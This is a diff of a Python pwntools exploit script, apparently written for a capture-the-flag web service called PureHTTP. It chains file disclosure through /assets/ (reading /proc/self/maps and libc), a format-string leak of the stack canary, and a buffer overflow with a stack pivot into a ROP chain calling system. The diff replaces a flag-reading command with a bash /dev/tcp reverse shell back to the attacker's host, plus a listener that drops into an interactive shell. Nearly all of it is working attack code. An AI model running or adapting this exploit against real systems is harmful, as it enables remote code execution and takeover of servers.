@@ -4,37 +4,84 @@
 Chain: LFI maps -> libc base; fmt %14$p -> canary; %29$p -> rbp_ss;
 body-param OOB -> timestamp = S; strcpy smashes up to canary;
 remove_newline writes the canary's NUL LSB back; saved RBP pivots
-parse_request's epilogue into the request buffer -> ROP -> system.
+parse_request's epilogue into the request buffer -> ROP -> system,
+which launches an interactive reverse shell back to this host.
 
-Usage: remote_rce.py [host] [port]
+Usage: remote_rce.py [host] [port] [lhost] [lport]
+       remote_rce.py [host] [port] [lport]
+       lhost/lport also come from LHOST / LPORT; lhost auto-detects.
 """
-import socket, struct, sys, re, subprocess, tempfile, os
+import argparse
+import os
+import re
+import sys
+import tempfile
 
-HOST = sys.argv[1] if len(sys.argv) > 1 else 'worker01.flag4jobs.live'
-PORT = int(sys.argv[2]) if len(sys.argv) > 2 else 12700
+from pwn import ELF, ROP, context, listen, p64, remote
+from pwnlib.util.net import interfaces4
 
-K_OFFSET   = 0x2040
-POS_CANARY = 14
-POS_RBP_SS = 29
+K_OFFSET    = 0x2040
+POS_CANARY  = 14
+POS_RBP_SS  = 29
+REV_TIMEOUT = 60
+
+context.log_level = os.environ.get('LOG_LEVEL', 'warning')
+
+
+def default_lhost():
+    """Return the first non-loopback IPv4 address, if one exists."""
+    for iface, addrs in interfaces4().items():
+        if iface in (b'lo', 'lo'):
+            continue
+        for addr in addrs:
+            if not addr.startswith('127.'):
+                return addr
+    return '127.0.0.1'
+
+
+def parse_cli():
+    parser = argparse.ArgumentParser(description='PureHTTP remote RCE -> interactive reverse shell')
+    parser.add_argument('host', type=str)
+    parser.add_argument('port',  type=int)
+    parser.add_argument('arg3', nargs='?', help='lhost, or lport if numeric')
+    parser.add_argument('arg4', nargs='?', type=int, help='lport when lhost is arg3')
+    parser.add_argument('--lhost', default=os.environ.get('LHOST'))
+    parser.add_argument('--lport', type=int, default=None)
+    ns = parser.parse_args()
+
+    lhost = ns.lhost
+    lport = ns.lport if ns.lport is not None else int(os.environ.get('LPORT', 4444))
+
+    if ns.arg3 is not None:
+        if ns.arg3.isdigit() and ns.arg4 is None:
+            lport = int(ns.arg3)
+        else:
+            lhost = ns.arg3
+            if ns.arg4 is not None:
+                lport = ns.arg4
+
+    if lhost is None:
+        lhost = default_lhost()
+    return ns.host, ns.port, lhost, lport
+
+
+HOST, PORT, LHOST, LPORT = parse_cli()
+
 
 def conn_send(raw, timeout=5):
-    s = socket.create_connection((HOST, PORT), 8)
-    s.sendall(raw)
-    s.settimeout(timeout)
-    data = b''
+    io = remote(HOST, PORT, timeout=timeout)
     try:
-        while True:
-            c = s.recv(65536)
-            if not c:
-                break
-            data += c
-    except socket.timeout:
-        pass
-    s.close()
-    return data
+        io.send(raw)
+        return io.recvall(timeout=timeout)
+    finally:
+        io.close()
+
 
 def http_get(path):
-    return conn_send(('GET %s HTTP/1.1\r\nHost: x\r\n\r\n' % path).encode())
+    if isinstance(path, str):
+        path = path.encode()
+    return conn_send(b'GET ' + path + b' HTTP/1.1\r\nHost: x\r\n\r\n')
+
 
 def contact(email):
     body = b'email=' + email
@@ -42,32 +89,33 @@ def contact(email):
            b'\r\nConnection: close\r\n\r\n' + body)
     return conn_send(raw)
 
+
 def lfi(path):
-    if isinstance(path, bytes):
-        path = path.decode()
-    data = http_get('/assets/' + path)
-    head, _, body = data.partition(b'\r\n\r\n')
+    if isinstance(path, str):
+        path = path.encode()
+    data = http_get(b'/assets/' + path)
+    _, _, body = data.partition(b'\r\n\r\n')
     return body
 
-def libc_offsets(libc_path, libc_bytes):
-    fd, p = tempfile.mkstemp(prefix='rlibc_')
-    os.write(fd, libc_bytes)
-    os.close(fd)
-    offs = {}
+
+def libc_offsets(libc_bytes):
+    fd, path = tempfile.mkstemp(prefix='rlibc_')
     try:
-        out = subprocess.run(['nm', '-D', p], capture_output=True, text=True).stdout
-        for line in out.splitlines():
-            parts = line.split()
-            if len(parts) == 3 and parts[2].split('@')[0] in ('system', 'exit'):
-                offs[parts[2].split('@')[0]] = int(parts[0], 16)
-        out = subprocess.run(['ROPgadget', '--binary', p], capture_output=True, text=True).stdout
-        for line in out.splitlines():
-            if line.strip().endswith('pop rdi ; ret'):
-                offs['pop_rdi'] = int(line.split(':')[0], 16)
-                break
+        with os.fdopen(fd, 'wb') as f:
+            f.write(libc_bytes)
+        elf = ELF(path, checksec=False)
+        rop = ROP(elf)
+        pop_rdi = rop.find_gadget(['pop rdi', 'ret'])
+        offs = {
+            'system': elf.sym['system'],
+            'exit': elf.sym['exit'],
+        }
+        if pop_rdi is not None:
+            offs['pop_rdi'] = pop_rdi.address
+        return offs
     finally:
-        os.unlink(p)
-    return offs
+        os.unlink(path)
+
 
 # 1. libc base + deployed libc path from maps
 maps = lfi('/proc/self/maps').decode(errors='replace')
@@ -82,9 +130,9 @@ assert libc_base, maps[:400]
 print('[+] libc base = %#x (%s)' % (libc_base, libc_path))
 
 # 2. offsets from the deployed libc itself
-libc_bytes = lfi(libc_path.encode())
+libc_bytes = lfi(libc_path)
 assert libc_bytes[:4] == b'\x7fELF', libc_bytes[:16]
-offs = libc_offsets(libc_path, libc_bytes)
+offs = libc_offsets(libc_bytes)
 print('[+] libc offsets:', {k: hex(v) for k, v in offs.items()})
 assert {'system', 'exit', 'pop_rdi'} <= offs.keys(), offs
 
@@ -96,7 +144,7 @@ vals = re.findall(r"We will contact you at '(0x[0-9a-f]+)", log)
 assert len(vals) >= 2, repr(log[-300:])
 canary = int(vals[-2], 16)
 rbp_ss = int(vals[-1], 16)
-cb = canary.to_bytes(8, 'little')
+cb = p64(canary)
 recvbuf = rbp_ss - K_OFFSET
 print('[+] canary = %#x  rbp_ss = %#x' % (canary, rbp_ss))
 print('[+] canary bytes = %s  recvbuf = %#x' % (cb.hex(), recvbuf))
@@ -107,53 +155,63 @@ if any(b in bad for b in cb[1:]):
     sys.exit(1)
 
 # 4. build exploit request
+rev_cmd = "bash -c 'bash -i >& /dev/tcp/%s/%d 0>&1'" % (LHOST, LPORT)
+cmd = rev_cmd.encode() + b'\x00'
+print('[+] reverse shell: %s' % rev_cmd)
+
 head = b'POST /contact-us HTTP/1.1\r\nHost: x\r\n\r\n'
 params = [('a%d=%d' % (i, i)).encode() for i in range(32)]
 body_prefix = b'&'.join(params) + b'&'
-chain = struct.pack('<QQQQ', libc_base + offs['pop_rdi'], 0, libc_base + offs['system'], libc_base + offs['exit'])
-cmd = b'ls -la > logs/rce_out.txt 2>&1; cat flag* >> logs/rce_out.txt 2>&1\x00'
+
+CHAIN_LEN = 4 * 8
+S_LEN = 24 + 1 + 7 + 6
+body_end = len(head) + len(body_prefix) + S_LEN + 1
 
 k = None
-body_end = len(head) + len(body_prefix) + 38 + 1
 for cand in range(max(body_end + 0x40, 0x100), 0x1000):
     if cand % 16 != 8:
         continue
-    rb = (recvbuf + cand).to_bytes(8, 'little')[:6]
+    rb = p64(recvbuf + cand)[:6]
     if any(b in bad or b in (0x09, 0x0b, 0x0c, 0x0d, 0x20) for b in rb):
         continue
-    if cand + 8 + len(chain) + len(cmd) + 8 > 8192:
+    if cand + 8 + CHAIN_LEN + 8 + len(cmd) > 8192:
         continue
     k = cand
     break
 assert k, 'no usable k'
-cmd_off = k + 8 + len(chain) + 8
-print('[+] k = %#x  rbp2 = %#x  cmd_off = %#x' % (k, recvbuf + k, cmd_off))
 
+cmd_off = k + 8 + CHAIN_LEN + 8
 rbp2 = recvbuf + k
-rb = rbp2.to_bytes(8, 'little')
-S = b'A' * 24 + b'\n' + cb[1:] + rb[:6]
+rb = p64(rbp2)[:6]
+print('[+] k = %#x  rbp2 = %#x  cmd_off = %#x' % (k, rbp2, cmd_off))
+
+S = b'A' * 24 + b'\n' + cb[1:] + rb
 req = bytearray(head + body_prefix + S + b'\x00')
 req += b'F' * (8192 - len(req))
 req[k-8:k] = cb
 req[k:k+8] = b'D' * 8
-ch = bytearray(chain)
-ch[8:16] = struct.pack('<Q', recvbuf + cmd_off)
-req[k+8:k+8+len(ch)] = ch
+chain = (p64(libc_base + offs['pop_rdi']) +
+         p64(recvbuf + cmd_off) +
+         p64(libc_base + offs['system']) +
+         p64(libc_base + offs['exit']))
+req[k+8:k+8+len(chain)] = chain
 req[cmd_off:cmd_off+len(cmd)] = cmd
 assert len(req) == 8192
 
-# 5. fire
-s = socket.create_connection((HOST, PORT), 8)
-s.sendall(bytes(req))
-s.settimeout(5)
-try:
-    while s.recv(65536):
-        pass
-except (socket.timeout, ConnectionResetError):
-    pass
-s.close()
+# 5. start the listener, fire the exploit, and catch the reverse shell
+print('[+] listening on 0.0.0.0:%d for reverse shell (advertising %s)' % (LPORT, LHOST))
+shell = listen(LPORT, bindaddr='0.0.0.0', fam='ipv4', timeout=REV_TIMEOUT)
 
-# 6. collect output written by the command
-out = lfi('logs/rce_out.txt')
-print('=== RCE OUTPUT ===')
-print(out.decode(errors='replace'))
+print('[+] firing exploit at %s:%d ...' % (HOST, PORT))
+wire = remote(HOST, PORT, timeout=5)
+wire.send(bytes(req))
+
+print('[+] waiting up to %ds for reverse shell ...' % REV_TIMEOUT)
+if shell.sock is None:
+    print('[-] timed out waiting for reverse shell; check that %s:%d is reachable from the target' % (LHOST, LPORT))
+    wire.close()
+    sys.exit(1)
+
+print('[+] reverse shell connected; dropping to interactive mode (Ctrl-D to exit)')
+wire.close()
+shell.interactive()
